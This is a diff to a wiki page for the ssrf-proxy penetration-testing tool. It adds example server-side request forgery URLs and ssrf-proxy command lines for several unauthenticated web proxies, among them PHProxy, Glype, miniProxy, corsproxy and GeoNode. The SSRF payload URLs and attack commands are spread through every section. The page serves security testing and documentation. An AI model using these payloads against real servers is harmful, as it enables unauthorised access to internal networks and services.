@@ -6,6 +6,7 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 * [[php-json-proxy|Vulnerable-Software#php-json-proxy]]
 * [[miniProxy|Vulnerable-Software#miniproxy]]
 * [[cors-proxy|Vulnerable-Software#cors-proxy]]
+* [[corsproxy|Vulnerable-Software#corsproxy]]
 * [[GeoNode|Vulnerable-Software#geonode]]
 
 ***
@@ -13,6 +14,12 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 ### PHProxy
 
 [PHProxy](https://sourceforge.net/projects/poxy/) (aka Poxy) is a web HTTP proxy written in PHP. The index.php file does not require authentication and allows users to perform SSRF.
+
+**Example SSRF**
+
+`http://poxy.local/poxy/index.php?q=http://example.com/&hl=1e9`
+
+**Usage**
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -33,6 +40,12 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 [Glype](https://www.glype.com/) is a web-based proxy script written in PHP. The browse.php file does not require authentication and allows users to perform SSRF.
 
+**Example SSRF**
+
+`http://glype.local/glype/browse.php?u=http://example.com/&f=norefer&b=4`
+
+**Usage**
+
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
   --forward-cookies --body-to-uri --auth-to-uri
@@ -43,6 +56,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 * `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
 * The proxy makes use of anti-hotlinking functionality. A cookie is required to access the proxy and must be provided like so: `--cookie "s=<COOKIE>"`
 * `--forward-cookies` can be used as the proxy has a cookie jar.
 
@@ -51,6 +65,12 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 ### php-simple-proxy
 
 [php-simple-proxy](https://github.com/cowboy/php-simple-proxy/) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The ba-simple-proxy.php file does not require authentication and allows users to perform SSRF.
+
+**Example SSRF**
+
+`http://php-simple-proxy.local/ba-simple-proxy.php?url=http://example.com/`
+
+**Usage**
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -73,6 +93,11 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 [php-json-proxy](https://github.com/maanas/php-json-proxy/) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The JsonProxy.php file does not require authentication and allows users to perform SSRF.
 
+**Example SSRF**
+
+`http://php-json-proxy.local/JsonProxy.php?url=http://example.com/?json`
+
+**Usage**
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
@@ -95,6 +120,12 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 [miniProxy](https://github.com/joshdick/miniProxy) is a web-based proxy script written in PHP. The miniProxy.php file does not require authentication and allows users to perform SSRF.
 
+**Example SSRF**
+
+`http://miniProxy.local/miniProxy/miniProxy.php/http://example.com/`
+
+**Usage**
+
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
   --body-to-uri --cookies-to-uri
@@ -112,6 +143,12 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 
 [cors-proxy](https://github.com/sbsz/cors-proxy) is a simple proxy written in PHP which allows websites to bypass the same origin policy. The index.php file does not require authentication and allows users to perform SSRF.
 
+**Example SSRF**
+
+`http://cors-proxy.local/cors-proxy/index.php?get=http://example.com/`
+
+**Usage**
+
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
   --body-to-uri --cookies-to-uri
@@ -122,12 +159,44 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 * The proxy returns the response, so `--guess-status` can be used.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
+
+***
+
+### corsproxy
+
+[CORS Proxy](https://github.com/gr2m/CORS-Proxy) is a simple proxy for nodejs which allows websites to bypass the same origin policy. By default, it binds to the local interface only.
+
+**Example SSRF**
+
+`http://corsproxy.local:1337/example.com`
+
+**Usage**
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules noproto
+  --url "http://corsproxy.local:1337/xxURLxx"
+```
+
+* The proxy returns the response, so `--guess-status` can be used.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
+* `--rules noproto` must be used as corsproxy does not accept a URL scheme in the destination URL.
+
 
 ***
 
 ### GeoNode
 
-[GeoNode](http://geonode.org/) features a [proxy](http://docs.geonode.org/en/master/reference/developers/django-apps.html#geonode-proxy-assist-javascript-applications-in-accessing-remote-servers) in debug mode (enabled by default) which allows unauthenticated users to perform SSRF. Allowed hosts can be restricted using `PROXY_ALLOWED_HOSTS`. This setting is empty by default. All versions of GeoNode prior to commit [26c157e76cf9fa9d64a0763e9b353c64c2208a1f](https://github.com/GeoNode/geonode/commit/26c157e76cf9fa9d64a0763e9b353c64c2208a1f) do not make use of host white listing.
+[GeoNode](http://geonode.org/) features a [proxy](http://docs.geonode.org/en/master/reference/developers/django-apps.html#geonode-proxy-assist-javascript-applications-in-accessing-remote-servers) which allows unauthenticated users to perform SSRF. Allowed hosts can be restricted using `PROXY_ALLOWED_HOSTS`, however this setting is ignored in debug mode (debug mode is enabled by default). All versions of GeoNode prior to commit [26c157e76cf9fa9d64a0763e9b353c64c2208a1f](https://github.com/GeoNode/geonode/commit/26c157e76cf9fa9d64a0763e9b353c64c2208a1f) do not make use of host white listing.
+
+**Example SSRF**
+
+`http://geonode.local/proxy/?url=http://example.com/`
+
+**Usage**
 
 ```sh
 $ ssrf-proxy --guess-mime --guess-status --ask-password
